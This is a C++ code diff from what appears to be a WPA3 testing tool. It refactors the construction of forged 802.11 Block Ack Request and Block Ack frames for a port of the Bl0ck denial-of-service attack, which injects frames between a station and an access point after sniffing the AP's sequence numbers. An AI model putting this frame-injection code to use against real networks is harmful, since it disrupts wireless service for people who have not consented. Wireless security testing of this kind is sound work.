@@ -33,6 +33,7 @@
 #include "visual/result_helper.h"
 // rewrite from python
 // https://github.com/efchatz/Bl0ck/tree/main?tab=readme-ov-file
+
 namespace wpa3_tester::bl0ck_attack {
 using namespace std;
 using namespace filesystem;
@@ -43,15 +44,12 @@ static frame_raw_t make_bar_or_ba_frame(
 	const uint16_t fn, const uint16_t sn) {
 	const auto rt = radiotap::make_tx_inject_hdr(radiotap::TX_NOACK | radiotap::TX_ORDER);
 	const auto ssc = static_cast<uint16_t>((sn << 4) | (fn & 0x0F));
+	const dot11::BARHdr hdr{ { { dot11::make_fc0(dot11::TYPE_CTRL, subtype), 0x00 }, 0, ap_mac, sta_mac },
+		dot11::BAR_CTRL_COMPRESSED, ssc };
 	frame_raw_t raw;
 	raw.insert(raw.end(), rt.begin(), rt.end());
-	raw.push_back(dot11::make_fc0(dot11::TYPE_CTRL, subtype));
-	raw.push_back(0x00); // fc1
-	raw.push_back(0x00); raw.push_back(0x00); // duration
-	raw.insert(raw.end(), ap_mac.bytes.begin(), ap_mac.bytes.end());  // RA = AP
-	raw.insert(raw.end(), sta_mac.bytes.begin(), sta_mac.bytes.end()); // TA = STA
-	raw.push_back(0x04); raw.push_back(0x00); // BAR/BA Control = 0x0004 (compressed, TID=0) //TODO remove hardcoded magic numbers, add to ctrl.h
-	raw.push_back(static_cast<uint8_t>(ssc)); raw.push_back(static_cast<uint8_t>(ssc >> 8));
+	const auto *p = reinterpret_cast<const uint8_t *>(&hdr);
+	raw.insert(raw.end(), p, p + sizeof(hdr));
 	return raw;
 }
 frame_raw_t get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint8_t fn, const uint16_t sn) {
@@ -83,6 +81,7 @@ struct BARSContext {
 	atomic<bool> has_sn{ false };
 	atomic<bool> stop{ false };
 };
+
 // dst_mac=STA: sniffs AP->STA QoS frames to get AP's current TX SN (paper BAR_SC.py: wlan dst STA)
 static void bars_sniffer_thread(
 	const MacAddr &dst_mac, const string &iface, BARSContext &ctx, const int timeout_sec) {
@@ -106,6 +105,7 @@ static void bars_sniffer_thread(
 		iface,
 		filter);
 }
+
 void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, const int frame_in_batch,
 	const string &attack_type, const int duration_sec, const bool is_random, const int ms_interval) {
 	assert(attack_type == "BAR" || attack_type == "BA" || attack_type == "BARS");
